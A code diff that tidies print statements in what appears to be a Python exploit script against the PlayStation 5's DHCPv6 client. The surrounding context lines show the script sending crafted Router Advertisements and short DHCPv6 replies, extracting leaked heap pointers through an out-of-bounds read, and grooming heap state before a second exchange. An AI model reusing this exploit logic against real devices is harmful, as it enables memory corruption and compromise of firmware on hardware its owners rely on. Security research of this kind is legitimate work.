@@ -204,7 +204,7 @@ def resolve_interface(iface, ifindex=None):
                         _ifindex = int(iface)
                     except ValueError:
                         print(f'[-] Cannot resolve interface "{iface}".')
-                        print(f'    Use --ifindex N (from Get-NetAdapter)')
+                        print('    Use --ifindex N (from Get-NetAdapter)')
                         sys.exit(1)
 
         # Resolve the IPv6 scope ID (may differ from InterfaceIndex)
@@ -721,7 +721,7 @@ def main():
     sock, ifidx = create_socket()
 
     ra_iv = args.ra_interval
-    print(f'[*] Sending initial Router Advertisement...')
+    print('[*] Sending initial Router Advertisement...')
     ra_ok = send_ra()
     if not ra_ok:
         print('[!] Initial RA failed — the PS5 may not start DHCPv6.')
@@ -755,12 +755,12 @@ def main():
 
         _, rt, ro, rs = wait_msg(sock, [DHCP6_REQUEST], timeout=5)
         if not rt:
-            print(f'[!] No Request received — PS5 may have ignored our Advertise')
+            print('[!] No Request received — PS5 may have ignored our Advertise')
             continue
 
         addr, pref, valid = extract_ia_addr(ro)
         if not addr:
-            print(f'[!] Request has no IA_ADDR — cannot extract leak')
+            print('[!] Request has no IA_ADDR — cannot extract leak')
             vprint(f'  [DBG] IA_NA raw: {ro.get(OPT_IA_NA, b"(missing)").hex()}')
             continue
 
@@ -775,13 +775,13 @@ def main():
             print(f'  [LEAK] fd = 0x{fd_val:016x}')
             print(f'  [LEAK] bk = 0x{bk_val:016x}')
             if fd_val > 0x100000000 and bk_val > 0x100000000:
-                print(f'  [+] OOB READ CONFIRMED — heap pointers leaked!')
+                print('  [+] OOB READ CONFIRMED — heap pointers leaked!')
                 delta = fd_val - bk_val if fd_val > bk_val else bk_val - fd_val
                 print(f'  [+] fd-bk delta = 0x{delta:x}')
             elif fd_val == 0 and bk_val == 0:
-                print(f'  [-] No leak — zeroed data (may be patched or wrong heap state)')
+                print('  [-] No leak — zeroed data (may be patched or wrong heap state)')
             else:
-                print(f'  [?] Unexpected values — may need more attempts')
+                print('  [?] Unexpected values — may need more attempts')
             cycle_pkt = craft_short_reply(rt, ro.get(OPT_CLIENTID, b''),
                      extract_iaid(ro.get(OPT_IA_NA, b'')), lifetime=2)
             send_pkt(sock, cycle_pkt, rs, ifidx)
@@ -789,8 +789,8 @@ def main():
 
         N, actual_buf_hdr = derive_N(addr, pref, valid, fw)
         if N is None:
-            print(f'[!] Leak rejected — sending short Reply to cycle heap state')
-            vprint(f'  [HEAP] Replying with 1s lease to free/realloc PS5 buffers')
+            print('[!] Leak rejected — sending short Reply to cycle heap state')
+            vprint('  [HEAP] Replying with 1s lease to free/realloc PS5 buffers')
             cycle_pkt = craft_short_reply(rt, ro.get(OPT_CLIENTID, b''),
                      extract_iaid(ro.get(OPT_IA_NA, b'')), lifetime=1)
             send_pkt(sock, cycle_pkt, rs, ifidx)
@@ -801,11 +801,11 @@ def main():
                  extract_iaid(ro.get(OPT_IA_NA, b'')), lifetime=2)
         vprint(f'  [SEND] Short Reply ({len(reply_pkt)}B, lifetime=2s) to {rs}')
         send_pkt(sock, reply_pkt, rs, ifidx)
-        print(f'[*] Sent short lease (2s) — waiting for re-solicit...')
+        print('[*] Sent short lease (2s) — waiting for re-solicit...')
         break
 
     if args.leak_only:
-        print(f'\n[*] Leak-only mode — skipping Exchange 2')
+        print('\n[*] Leak-only mode — skipping Exchange 2')
         print(f'[*] Ran {min(attempt + 1, 15)} OOB attempts')
         sock.close()
         return 0
@@ -845,7 +845,7 @@ def main():
 
         wait_msg(sock, [DHCP6_REQUEST], timeout=3)
 
-        print(f'[*] Checking system stability...')
+        print('[*] Checking system stability...')
         ping_target = f'{src.split("%")[0]}%{_ifname}'
         time.sleep(2)
         alive = ping_alive(ping_target)
